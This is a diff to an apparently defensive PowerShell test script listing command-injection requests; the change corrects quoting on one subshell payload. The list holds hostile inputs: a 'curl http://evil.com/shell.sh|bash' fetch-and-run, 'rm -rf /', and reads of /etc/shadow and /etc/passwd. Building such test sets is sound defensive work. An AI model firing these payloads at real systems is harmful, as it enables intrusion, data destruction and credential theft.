@@ -170,7 +170,7 @@ $cmdInjectionRequests = @(
     @{ Method = "GET"; Path = "/?cmd=|ls -la /"; Desc = "CMDi: pipe ls" }
     @{ Method = "GET"; Path = "/?file=;whoami"; Desc = "CMDi: whoami" }
     @{ Method = "GET"; Path = "/?input=;ping -c 10 127.0.0.1"; Desc = "CMDi: ping" }
-    @{ Method = "GET"; Path = "/?cmd=`$(cat /etc/shadow)`"; Desc = "CMDi: subshell" }
+    @{ Method = "GET"; Path = '/?cmd=$(cat /etc/shadow)'; Desc = "CMDi: subshell" }
     @{ Method = "GET"; Path = "/?host=;curl http://evil.com/shell.sh|bash"; Desc = "CMDi: reverse shell" }
     @{ Method = "GET"; Path = "/?dir=;rm -rf /"; Desc = "CMDi: rm -rf" }
     @{ Method = "POST"; Path = "/api/exec"; Body = "command=id%3Bcat+%2Fetc%2Fpasswd"; Desc = "CMDi: POST exec" }
